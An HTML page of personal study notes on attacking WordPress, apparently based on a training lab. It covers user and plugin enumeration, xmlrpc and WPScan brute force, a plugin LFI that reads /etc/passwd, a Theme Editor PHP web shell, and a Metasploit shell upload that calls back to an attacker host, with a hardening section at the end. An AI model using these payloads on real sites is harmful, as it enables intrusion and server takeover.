@@ -1,0 +1,217 @@
+<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>Attacking WordPress</title><style>
+:root{--bg:#0a0e14;--panel:#111722;--panel2:#141b26;--border:#22303f;--green:#9fef00;--green-dim:#5c7a17;--white:#e6edf3;--grey:#8b95a1;--red:#ff5c5c;--orange:#ffb454;--blue:#58a6ff;}
+*{box-sizing:border-box;}body{background:var(--bg);color:var(--white);margin:0;padding:0;font-family:'Segoe UI',Arial,sans-serif;line-height:1.65;}
+.page{max-width:960px;margin:0 auto;padding:40px 28px 80px;}
+h1,h2,h3{font-family:'Consolas','Menlo',monospace;color:var(--white);}
+code{font-family:'Consolas','Menlo',monospace;background:#1a2230;color:var(--green);padding:1px 5px;border-radius:3px;font-size:.91em;}
+.cover{text-align:center;padding:80px 20px 50px;border-bottom:2px solid var(--green);margin-bottom:10px;}
+.cover-badge{display:inline-block;color:var(--bg);background:var(--green);font-family:'Consolas',monospace;font-weight:bold;padding:6px 16px;border-radius:3px;letter-spacing:2px;font-size:13px;}
+.cover-title{font-size:32px;margin:22px 0 12px;}.cover-sub{color:var(--grey);font-size:15px;margin-bottom:30px;}
+.cover-meta div{border-left:3px solid var(--green-dim);padding:5px 13px;font-size:13.5px;max-width:620px;margin:10px auto;}
+.toc{padding:28px 0 8px;}.toc h2{color:var(--green);font-size:13px;letter-spacing:3px;text-transform:uppercase;border-bottom:1px solid var(--border);padding-bottom:9px;}
+.toc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:13px;}
+.toc-item{display:flex;align-items:center;gap:10px;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:10px 13px;text-decoration:none;color:var(--white);font-size:13.5px;}
+.toc-num{color:var(--green);font-family:'Consolas',monospace;font-weight:bold;font-size:12px;}
+.module{padding:36px 0;border-top:1px solid var(--border);}
+.module h2{font-size:20px;display:flex;align-items:center;gap:12px;margin-bottom:14px;}
+.tag{background:var(--green);color:var(--bg);font-size:12px;padding:3px 9px;border-radius:4px;font-weight:bold;}
+.module h3{color:var(--green);font-size:15px;margin-top:22px;border-left:3px solid var(--green);padding-left:9px;}
+p{color:#c8d1dc;font-size:15px;}
+pre.code{background:#0d1117;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:6px;padding:11px 14px;overflow-x:auto;white-space:pre-wrap;word-wrap:break-word;margin:9px 0;}
+pre.code code{background:none;padding:0;color:var(--white);font-size:13px;}
+pre.code .usr{color:var(--green);} pre.code .path{color:var(--blue);} pre.code .dollar{color:var(--grey);}
+.code-label{color:var(--blue);font-size:10px;letter-spacing:1px;text-transform:uppercase;margin:11px 0 -4px 0;font-family:'Consolas',monospace;}
+pre.output{background:#0a0e14;border:1px solid var(--border);border-radius:6px;padding:11px 14px;white-space:pre-wrap;word-wrap:break-word;margin:5px 0 12px;color:#9fb0c3;font-size:12.5px;}
+.opts{width:100%;border-collapse:collapse;margin:9px 0 15px;font-size:13px;}
+.opts th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.opts td{padding:8px 9px;border-bottom:1px solid #1a2230;color:#c8d1dc;vertical-align:top;}
+.opts td.flag{font-family:'Consolas',monospace;color:var(--green);white-space:nowrap;font-weight:bold;}
+.cheat{width:100%;border-collapse:collapse;margin:12px 0;font-size:12px;}
+.cheat th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.cheat td{padding:6px 9px;border-bottom:1px solid #1a2230;vertical-align:top;}
+.callout{display:flex;gap:10px;background:var(--panel2);border-radius:6px;padding:10px 14px;margin:12px 0;font-size:13.5px;color:#c8d1dc;border-left:3px solid var(--grey);}
+.callout.tip{border-left-color:var(--green);} .callout.warn{border-left-color:var(--orange);} .callout.note{border-left-color:var(--blue);}
+.diagram{margin:14px 0;border-radius:10px;overflow:hidden;box-shadow:0 0 0 1px var(--border);}
+.diagram svg{display:block;width:100%;height:auto;}
+footer{text-align:center;padding:28px 20px;color:var(--grey);font-size:12px;border-top:1px solid var(--border);font-family:'Consolas',monospace;}
+@media print{body{background:#0a0e14!important;-webkit-print-color-adjust:exact;print-color-adjust:exact;}}
+@media (max-width:700px){.toc-grid{grid-template-columns:1fr;}}
+</style>
+<body><div class='page'><section class="cover">
+<div class="cover-badge">WEB &middot; CMS</div>
+<h1 class="cover-title">ATTACKING WORDPRESS</h1>
+<p class="cover-sub">Enumeration &middot; WPScan &middot; Plugin Exploitation &middot; Theme Editor RCE &middot; Metasploit</p>
+<div class="cover-meta">
+<div><span>Focus</span>Full compromise path for a WordPress site and its underlying web server</div>
+</div></section><section class="toc"><h2>Contents</h2><div class="toc-grid">
+<a class="toc-item" href="#s01"><span class="toc-num">01</span><span>Intro &amp; CMS Overview</span></a>
+<a class="toc-item" href="#s02"><span class="toc-num">02</span><span>WordPress Structure</span></a>
+<a class="toc-item" href="#s03"><span class="toc-num">03</span><span>User Roles</span></a>
+<a class="toc-item" href="#s04"><span class="toc-num">04</span><span>Core Version Enumeration</span></a>
+<a class="toc-item" href="#s05"><span class="toc-num">05</span><span>Plugins &amp; Themes Enumeration</span></a>
+<a class="toc-item" href="#s06"><span class="toc-num">06</span><span>Directory Indexing</span></a>
+<a class="toc-item" href="#s07"><span class="toc-num">07</span><span>User Enumeration</span></a>
+<a class="toc-item" href="#s08"><span class="toc-num">08</span><span>Login Brute Force</span></a>
+<a class="toc-item" href="#s09"><span class="toc-num">09</span><span>WPScan Overview</span></a>
+<a class="toc-item" href="#s10"><span class="toc-num">10</span><span>WPScan Enumeration</span></a>
+<a class="toc-item" href="#s11"><span class="toc-num">11</span><span>Exploiting a Vulnerable Plugin</span></a>
+<a class="toc-item" href="#s12"><span class="toc-num">12</span><span>Attacking WordPress Users</span></a>
+<a class="toc-item" href="#s13"><span class="toc-num">13</span><span>RCE via the Theme Editor</span></a>
+<a class="toc-item" href="#s14"><span class="toc-num">14</span><span>Attacking with Metasploit</span></a>
+<a class="toc-item" href="#s15"><span class="toc-num">15</span><span>Hardening</span></a>
+<a class="toc-item" href="#s16"><span class="toc-num">16</span><span>Cheat Sheet</span></a>
+</div></section><section class="module" id="s01"><h2><span class="tag">01</span> Intro &amp; CMS Overview</h2>
+<p>WordPress powers roughly one-third of all websites. It's PHP-based, usually runs on Apache + MySQL (a LAMP stack), and its real attack surface is its extensibility -- third-party themes and plugins, which account for the vast majority of its CVEs.</p>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>A CMS splits into a Content Management Application (CMA -- the editing interface) and a Content Delivery Application (CDA -- the backend that renders it). Good CMS hygiene = regular updates, careful user/role management, and vetted extensions.</div></div>
+</section><section class="module" id="s02"><h2><span class="tag">02</span> WordPress Structure</h2>
+<div class="code-label">Default file structure (webroot, typically /var/www/html)</div>
+<pre class="code"><code>waell@htb[/htb]$ tree -L 1 /var/www/html
+.
++-- index.php            (homepage)
++-- license.txt           (often leaks the installed version)
++-- wp-admin              (login page + backend dashboard)
++-- wp-config.php         (DB creds, auth keys/salts, table prefix)
++-- wp-content            (plugins/ themes/ uploads/)
++-- wp-includes           (core: certs, fonts, JS, widgets)
++-- xmlrpc.php            (legacy remote API -- login brute-force target)
++-- wp-login.php</code></pre>
+<p>Login page can live at <code>/wp-admin/login.php</code>, <code>/wp-admin/wp-login.php</code>, <code>/login.php</code>, or <code>/wp-login.php</code> -- and can be renamed.</p>
+<div class="code-label">wp-config.php -- the single highest-value file if ever readable (LFI/traversal)</div>
+<pre class="code"><code>define( 'DB_NAME', 'database_name_here' );
+define( 'DB_USER', 'username_here' );
+define( 'DB_PASSWORD', 'password_here' );
+define( 'DB_HOST', 'localhost' );
+define( 'AUTH_KEY', 'put your unique phrase here' );   /* + 7 more keys/salts */
+$table_prefix = 'wp_';</code></pre>
+</section><section class="module" id="s03"><h2><span class="tag">03</span> User Roles</h2>
+<table class='opts'><thead><tr><th>Role</th><th>Capability</th></tr></thead><tbody>
+<tr><td class='flag'>Administrator</td><td>Full control -- users, posts, source code editing</td></tr>
+<tr><td class='flag'>Editor</td><td>Publish/manage posts, including other users' posts</td></tr>
+<tr><td class='flag'>Author</td><td>Publish/manage their own posts</td></tr>
+<tr><td class='flag'>Contributor</td><td>Write/manage own posts but cannot publish</td></tr>
+<tr><td class='flag'>Subscriber</td><td>Browse posts, edit own profile only</td></tr>
+</tbody></table>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>RCE on the server usually needs Administrator (Theme Editor), but Editors/Authors can still have access to vulnerable plugin features normal users can't reach.</div></div>
+</section><section class="module" id="s04"><h2><span class="tag">04</span> Core Version Enumeration</h2>
+<div class="code-label">Meta generator tag (view-source or cURL)</div>
+<pre class="code"><code>curl -s -X GET http://blog.inlanefreight.com | grep '&lt;meta name="generator"'
+-&gt; &lt;meta name="generator" content="WordPress 5.3.3" /&gt;</code></pre>
+<p>Version also leaks via <code>?ver=X.X.X</code> query strings on bundled CSS/JS files, and via <code>readme.html</code> in the webroot on older installs.</p>
+</section><section class="module" id="s05"><h2><span class="tag">05</span> Plugins &amp; Themes Enumeration</h2>
+<div class="code-label">Passive -- pull plugin/theme paths straight out of the page source</div>
+<pre class="code"><code>curl -s -X GET http://blog.inlanefreight.com | sed 's/href=/\n/g' | sed 's/src=/\n/g' \
+  | grep 'wp-content/plugins/*' | cut -d"'" -f2</code></pre>
+<div class="code-label">Active -- probe for a plugin/theme directory directly</div>
+<pre class="code"><code>curl -I -X GET http://blog.inlanefreight.com/wp-content/plugins/mail-masta
+-&gt; HTTP/1.1 301 Moved Permanently    (exists, confirmed by Location header)
+curl -I -X GET http://blog.inlanefreight.com/wp-content/plugins/someplugin
+-&gt; HTTP/1.1 404 Not Found            (doesn't exist)</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Response headers can also leak plugin version numbers. For speed at scale, script this loop or let WPScan do it.</div></div>
+</section><section class="module" id="s06"><h2><span class="tag">06</span> Directory Indexing</h2>
+<p>Deactivating a vulnerable plugin does NOT remove its files or improve security -- they're often still browsable.</p>
+<div class="code-label">Browse an exposed plugin directory straight from the command line</div>
+<pre class="code"><code>curl -s -X GET http://blog.inlanefreight.com/wp-content/plugins/mail-masta/ | html2text
+
+****** Index of /wp-content/plugins/mail-masta ******
+[DIR] amazon_api/
+[DIR] inc/
+[DIR] lib/
+[   ] plugin-interface.php   88K
+[TXT] readme.txt             2.2K</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Directory indexing lets you walk the whole plugin tree looking for vulnerable scripts -- it should be disabled on any production web server.</div></div>
+</section><section class="module" id="s07"><h2><span class="tag">07</span> User Enumeration</h2>
+<div class="code-label">Method 1 -- the author parameter (admin is usually user ID 1)</div>
+<pre class="code"><code>curl -s -I http://blog.inlanefreight.com/?author=1
+-&gt; 301, Location: .../index.php/author/admin/     (user exists)
+curl -s -I http://blog.inlanefreight.com/?author=100
+-&gt; 404 Not Found                                   (user doesn't exist)</code></pre>
+<div class="code-label">Method 2 -- the REST JSON endpoint (full list pre-4.7.1, existence check after)</div>
+<pre class="code"><code>curl http://blog.inlanefreight.com/wp-json/wp/v2/users | jq</code></pre>
+<pre class="output">[ {"id":1,"name":"admin", ...}, {"id":2,"name":"ch4p", ...} ]</pre>
+</section><section class="module" id="s08"><h2><span class="tag">08</span> Login Brute Force</h2>
+<p>Brute-force either the normal login page or <code>xmlrpc.php</code> (faster -- one POST per attempt, no page rendering).</p>
+<div class="code-label">xmlrpc.php -- valid credentials</div>
+<pre class="code"><code>curl -X POST -d "&lt;methodCall&gt;&lt;methodName&gt;wp.getUsersBlogs&lt;/methodName&gt;&lt;params&gt;&lt;param&gt;&lt;value&gt;admin&lt;/value&gt;&lt;/param&gt;&lt;param&gt;&lt;value&gt;CORRECT-PASSWORD&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;" \
+  http://blog.inlanefreight.com/xmlrpc.php
+-&gt; &lt;value&gt;&lt;struct&gt;&lt;member&gt;&lt;name&gt;isAdmin&lt;/name&gt;&lt;value&gt;&lt;boolean&gt;1&lt;/boolean&gt;...</code></pre>
+<div class="code-label">Invalid credentials</div>
+<pre class="output">&lt;fault&gt;...&lt;faultCode&gt;403&lt;/faultCode&gt;...Incorrect username or password.</pre>
+</section><section class="module" id="s09"><h2><span class="tag">09</span> WPScan Overview</h2>
+<div class="code-label">Install &amp; verify</div>
+<pre class="code"><code>gem install wpscan
+wpscan --hh   # full usage menu</code></pre>
+<p>Pull in vulnerability/PoC data from WPVulnDB via an API token (free tier: 50 requests/day) with <code>--api-token</code>.</p>
+</section><section class="module" id="s10"><h2><span class="tag">10</span> WPScan Enumeration</h2>
+<div class="code-label">Default scan -- plugins, themes, users, media, backups, vulnerable components</div>
+<pre class="code"><code>wpscan --url http://blog.inlanefreight.com --enumerate --api-token &lt;token&gt;</code></pre>
+<pre class="output">[+] WordPress version 5.3.2 identified (Latest, released on 2019-12-18)
+[+] WordPress theme in use: twentytwenty (out of date)
+[+] mail-masta
+    [!] Mail Masta 1.0 - Unauthenticated LFI
+    [!] Mail Masta 1.0 - Multiple SQL Injection
+[+] wp-google-places-review-slider
+    [!] WP Google Review Slider &lt;= 6.1 - Authenticated SQLi
+[i] Users: admin, david, roger</pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Restrict scope with <code>--enumerate ap</code> (all plugins), <code>vp</code> (vulnerable plugins), <code>u</code> (users), etc. Default threads: 5 (<code>-t</code> to change).</div></div>
+</section><section class="module" id="s11"><h2><span class="tag">11</span> Exploiting a Vulnerable Plugin</h2>
+<p>WPScan flagged Mail Masta 1.0 -- unauthenticated LFI via the <code>pl</code> parameter.</p>
+<div class="code-label">Confirm the LFI</div>
+<pre class="code"><code>curl http://blog.inlanefreight.com/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd</code></pre>
+<pre class="output">root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+...</pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Always chase the exploit-db/WPVulnDB link WPScan gives you -- it usually hands you the exact vulnerable path and parameter.</div></div>
+</section><section class="module" id="s12"><h2><span class="tag">12</span> Attacking WordPress Users</h2>
+<div class="code-label">WPScan password brute-force across multiple users -- xmlrpc preferred (faster than wp-login)</div>
+<pre class="code"><code>wpscan --password-attack xmlrpc -t 20 -U admin,david -P passwords.txt --url http://blog.inlanefreight.com</code></pre>
+<pre class="output">[SUCCESS] - admin / sunshine1
+[i] Valid Combinations Found:
+ | Username: admin, Password: sunshine1</pre>
+</section><section class="module" id="s13"><h2><span class="tag">13</span> RCE via the Theme Editor</h2>
+<p>With admin creds: <b>Appearance &gt; Theme Editor</b>, select an <i>inactive</i> theme (never the live one), edit a non-critical file (e.g. 404.php):</p>
+<pre class="code"><code>&lt;?php
+system($_GET['cmd']);
+/* ... rest of the original 404 template ... */</code></pre>
+<div class="code-label">Trigger it</div>
+<pre class="code"><code>curl -X GET "http://TARGET/wp-content/themes/twentyseventeen/404.php?cmd=id"
+-&gt; uid=1000(wp-user) gid=1000(wp-user) groups=1000(wp-user)</code></pre>
+</section><section class="module" id="s14"><h2><span class="tag">14</span> Attacking with Metasploit</h2>
+<div class="code-label">wp_admin_shell_upload -- needs valid admin creds</div>
+<pre class="code"><code>msfconsole
+msf5 &gt; search wp_admin
+msf5 &gt; use exploit/unix/webapp/wp_admin_shell_upload
+msf5 exploit(...) &gt; set rhosts blog.inlanefreight.com
+msf5 exploit(...) &gt; set username admin
+msf5 exploit(...) &gt; set password Winter2020
+msf5 exploit(...) &gt; set lhost &lt;attacker ip&gt;
+msf5 exploit(...) &gt; run</code></pre>
+<pre class="output">[+] Authenticated with WordPress
+[*] Uploading payload...
+[+] Meterpreter session 1 opened
+meterpreter &gt; getuid -&gt; Server username: www-data (33)</pre>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>Set <code>VHOST</code> as well when the target uses name-based virtual hosting (common in labs).</div></div>
+</section><section class="module" id="s15"><h2><span class="tag">15</span> Hardening</h2>
+<table class='opts'><thead><tr><th>Control</th><th>Detail</th></tr></thead><tbody>
+<tr><td class='flag'>Keep everything updated</td><td>Core, plugins, themes -- enable auto-update in wp-config.php if acceptable</td></tr>
+<tr><td class='flag'>Vet extensions</td><td>Only install from WordPress.org; check reviews, install count, last-updated date</td></tr>
+<tr><td class='flag'>Remove unused plugins/themes</td><td>Deactivating isn't enough -- the files stay exploitable on disk</td></tr>
+<tr><td class='flag'>Security plugin</td><td>Sucuri / iThemes Security / Wordfence -- WAF, malware scan, brute-force protection</td></tr>
+<tr><td class='flag'>User hygiene</td><td>Rename/disable the default admin account, enforce strong passwords + 2FA, least privilege</td></tr>
+<tr><td class='flag'>Config hardening</td><td>Disable user enumeration, rate-limit logins, relocate/rename wp-login.php</td></tr>
+</tbody></table>
+</section><section class="module" id="s16"><h2><span class="tag">16</span> Cheat Sheet</h2>
+<table class='cheat'><thead><tr><th>What</th><th>Command / Payload</th></tr></thead><tbody>
+<tr><td>Version (passive)</td><td><code>curl -s URL | grep '&lt;meta name="generator"'</code></td></tr>
+<tr><td>Plugins (passive)</td><td><code>curl -s URL | sed 's/href=/\n/g;s/src=/\n/g' | grep wp-content/plugins</code></td></tr>
+<tr><td>Plugin/theme exists?</td><td><code>curl -I URL/wp-content/plugins/&lt;name&gt;</code> -- 301/200 = exists, 404 = not</td></tr>
+<tr><td>Directory indexing</td><td><code>curl -s URL/wp-content/plugins/&lt;name&gt;/ | html2text</code></td></tr>
+<tr><td>User enum (author param)</td><td><code>curl -s -I "URL/?author=1"</code> -- 301 = valid, 404 = invalid</td></tr>
+<tr><td>User enum (JSON)</td><td><code>curl URL/wp-json/wp/v2/users | jq</code></td></tr>
+<tr><td>xmlrpc login test</td><td><code>curl -X POST -d "&lt;methodCall&gt;...wp.getUsersBlogs..." URL/xmlrpc.php</code></td></tr>
+<tr><td>Full WPScan enum</td><td><code>wpscan --url URL --enumerate --api-token TOKEN</code></td></tr>
+<tr><td>WPScan brute force</td><td><code>wpscan --password-attack xmlrpc -t 20 -U user1,user2 -P pass.txt --url URL</code></td></tr>
+<tr><td>Mail Masta LFI</td><td><code>URL/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd</code></td></tr>
+<tr><td>Theme Editor RCE</td><td>Inactive theme -&gt; 404.php -&gt; <code>system($_GET['cmd']);</code> -&gt; <code>404.php?cmd=id</code></td></tr>
+<tr><td>Metasploit admin-to-shell</td><td><code>exploit/unix/webapp/wp_admin_shell_upload</code> (set RHOSTS/VHOST/USERNAME/PASSWORD/LHOST)</td></tr>
+</tbody></table>
+</section><footer>Attacking WordPress &middot; Enumeration to Full Compromise &middot; Personal study reference</footer></div></body></html>
